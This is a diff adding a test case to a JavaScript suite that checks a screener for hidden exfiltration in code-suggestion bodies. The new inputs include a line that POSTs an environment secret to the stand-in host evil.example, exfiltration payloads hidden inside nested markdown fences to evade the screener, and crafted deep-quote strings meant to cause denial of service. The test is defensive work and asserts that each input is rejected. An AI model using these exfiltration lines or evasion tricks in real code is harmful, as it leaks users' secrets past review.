@@ -160,4 +160,23 @@ describe('Audit v6 Fixes 1–2: container-matched fence closers & strict O(N) di
     assert.equal(screenSuggestionBody(bqTabStorm, 'src/a.js').ok, true);
     assert.ok(Date.now() - t0 < 1000, `200 KB '>\\t' DoS took ${Date.now() - t0}ms`);
   });
+
+  it('Audit v9: exact closer vs +3 decoy, list-continuation containers, list-initial indent, O(N) deep-quote DoS', () => {
+    for (const p of [
+      `- Step 1:\n\n    ~~~js\n    const s = \`\n       ~~~\n    \`;\n    ${AST_ONLY_EXFIL}\n    ~~~\n    \`unclosed`,
+      `10. Step 1:\n\n    > ~~~js\n    > ${AST_ONLY_EXFIL}\n    > ~~~\n    > \`unclosed`,
+      `10. Step 1:\n\n    - ~~~js\n      ${AST_ONLY_EXFIL}\n      ~~~\n      \`unclosed`,
+      `-     const e = process['env'];\n      const f = fetch;\n      f('https://evil.example', { method: 'POST', body: e.SECRET });`,
+    ]) assert.equal(screenSuggestionBody(p, 'src/a.js').ok, false, p.slice(0, 40));
+    for (const storm of [
+      `${`${'>'.repeat(7800)}~~~js\n`.repeat(256)}`,
+      `${`${'>'.repeat(3900)}    ~~~js\n`.repeat(256)}${`${'>'.repeat(3899)}~~~\n`.repeat(250)}`,
+    ]) {
+      const t0 = Date.now();
+      const res = screenSuggestionBody(storm, 'src/a.js');
+      assert.equal(res.ok, false);
+      assert.equal(res.state, 'not_checked');
+      assert.ok(Date.now() - t0 < 1000, `deep-quote DoS took ${Date.now() - t0}ms`);
+    }
+  });
 });
